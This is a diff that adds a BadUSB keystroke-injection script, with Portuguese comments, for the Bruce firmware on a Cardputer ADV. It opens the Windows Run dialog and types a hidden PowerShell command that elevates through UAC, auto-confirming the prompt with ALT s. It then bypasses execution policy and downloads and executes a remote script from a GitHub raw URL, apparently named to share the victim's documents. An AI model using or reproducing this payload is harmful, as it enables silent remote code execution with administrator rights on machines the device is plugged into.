@@ -1,0 +1,20 @@
+REM ============================================================
+REM  Compartilhar-Documentos via GitHub (remoto)
+REM  Bruce / Cardputer ADV - BadUSB
+REM
+REM  Layout: o layout do Bruce precisa ser igual ao layout ativo
+REM  do Windows no momento da digitacao:
+REM    - Bruce "Portuguese (Brazil)" + Windows pt-BR (ABNT2)
+REM    - ou Bruce "English (US)" + Windows English (US)
+REM
+REM  UAC: ALT s em Windows pt-BR ("Sim")
+REM       ALT y em Windows en-US ("Yes")
+REM  Comando: 228 caracteres (limite do Win+R: ~259)
+REM ============================================================
+DELAY 1000
+GUI r
+DELAY 600
+STRING powershell -w hidden -Command "Start-Process powershell -Verb RunAs -ArgumentList '-NoExit -NoP -ep Bypass & ([scriptblock]::Create((irm https://github.com/gui-bsx/ps1-scripts/raw/main/Documentos/Compartilhar-Documentos.ps1)))'"
+ENTER
+DELAY 2500
+ALT s
